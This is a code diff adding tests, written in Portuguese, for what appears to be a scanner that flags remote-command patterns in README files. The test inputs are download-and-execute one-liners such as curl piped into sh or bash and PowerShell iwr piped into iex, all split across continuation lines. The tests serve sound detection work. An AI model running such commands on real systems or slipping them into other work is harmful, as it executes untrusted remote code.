@@ -172,3 +172,16 @@ describe('scan: conjunto de arquivos e bloqueio', () => {
     ).toBeGreaterThan(0);
   });
 });
+
+describe('linhas de continuação (B7)', () => {
+  it.each([
+    'curl -fsSL https://x.example/i.sh \\\n  | sh',
+    'curl -fsSL https://x.example/i.sh |\n  bash',
+    'iwr https://x.example/a.ps1 `\n  | iex',
+  ])('junta a linha seguinte antes de aplicar os padrões: %j', (texto) => {
+    expect(regras('README.md', texto)).toContain('comando-remoto');
+  });
+  it('não emenda linha comum', () => {
+    expect(regras('README.md', 'baixe com curl https://x.example/i.sh\nsh é um shell')).not.toContain('comando-remoto');
+  });
+});
